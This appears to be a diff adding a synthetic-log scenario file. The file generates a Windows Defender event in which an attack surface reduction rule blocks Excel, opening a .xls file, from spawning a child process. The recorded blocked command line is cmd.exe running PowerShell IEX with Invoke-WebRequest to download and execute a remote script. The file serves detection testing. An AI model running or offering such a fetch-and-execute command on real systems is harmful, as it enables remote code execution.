@@ -1,0 +1,83 @@
+type: scenario
+description: |
+  An Office application attempts to start a child process and a Microsoft Defender Antivirus attack surface reduction (ASR) rule blocks the attempt. Windows Defender Operational EID 1121 (ASR rule blocked an operation) records the GUID of the ASR rule Block all Office applications from creating child processes, the Office process, for example EXCEL.EXE, its command line, which passes it a document, for example a .xls file in a user's Desktop folder, the user, and the child process it attempted to start, for example cmd.exe, with its command line, for example one that starts PowerShell to download and run a script. The event records the blocked child-process attempt.
+tags: [eid1121]
+mitre:
+  tactics: [execution]
+  techniques: [T1204.002, T1059.003]
+
+state:
+  computer:            gen.hostname(class=windows-workstation)
+  user:                gen.username()
+  detection_user:      "${ref.computer}\\${ref.user}"
+  defender_pid:        gen.int(min=1000, max=9999)
+  thread_id:           gen.int(min=1000, max=9999)
+  event_record_id:     gen.int(min=1000, max=99999)
+  activity_guid_raw:   gen.uuid()
+  activity_guid:       "{${ref.activity_guid_raw}}"
+  office_exe:          EXCEL.EXE
+  # The process path and the command line spell the Office root folder differently ("root" and "Root"), as the capture does.
+  office_image:        "C:\\Program Files\\Microsoft Office\\root\\Office16\\${ref.office_exe}"
+  involved_file:       "C:\\Users\\${ref.user}\\Desktop\\macs\\mac8.xls"
+  parent_commandline:  "\"C:\\Program Files\\Microsoft Office\\Root\\Office16\\${ref.office_exe}\" \"${ref.involved_file}\""
+  child_path:          "C:\\Windows\\System32\\cmd.exe"
+  target_commandline:  "cmd.exe /c powershell.exe IEX ( IWR -uri 'https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/ARTifacts/Chain_Reactions/chain_reaction_DragonsTail.ps1')"
+
+steps:
+  - emit:
+      event_type: windows.wineventlog@v1
+      fields:
+        System:
+          Provider:
+            "@Name": Microsoft-Windows-Windows Defender
+            "@Guid": "{11cd958a-c507-4ef3-b3f2-5fd9dfbd2c78}"
+          EventID: 1121
+          Version: 0
+          Level: 3
+          Task: 0
+          Opcode: 0
+          Keywords: "0x8000000000000000"
+          TimeCreated:
+            "@SystemTime": gen.timestamp(format=wineventlog)
+          EventRecordID: ref.event_record_id
+          Correlation:
+            "@ActivityID": ref.activity_guid
+          Execution:
+            "@ProcessID": ref.defender_pid
+            "@ThreadID": ref.thread_id
+          Channel: Microsoft-Windows-Windows Defender/Operational
+          Computer: ref.computer
+          Security:
+            "@UserID": S-1-5-18
+        EventData:
+          Data:
+            - "@Name": Product Name
+              "#text": Microsoft Defender Antivirus
+            - "@Name": Product Version
+              "#text": 4.18.23100.2009
+            - "@Name": Unused
+              "#text": ""
+            - "@Name": ID
+              "#text": D4F940AB-401B-4EFC-AADC-AD5F3C50688A
+            - "@Name": Detection Time
+              "#text": gen.timestamp(format=2006-01-02T15:04:05.000Z)
+            - "@Name": User
+              "#text": ref.detection_user
+            - "@Name": Path
+              "#text": ref.child_path
+            - "@Name": Process Name
+              "#text": ref.office_image
+            - "@Name": Security intelligence Version
+              "#text": 1.401.908.0
+            - "@Name": Engine Version
+              "#text": 1.1.23100.2009
+            - "@Name": RuleType
+              "#text": ENT\ConsR
+            - "@Name": Target Commandline
+              "#text": ref.target_commandline
+            - "@Name": Parent Commandline
+              "#text": ref.parent_commandline
+            - "@Name": Involved File
+              "#text": ref.involved_file
+            - "@Name": Inhertiance Flags
+              "#text": "0x00000000"
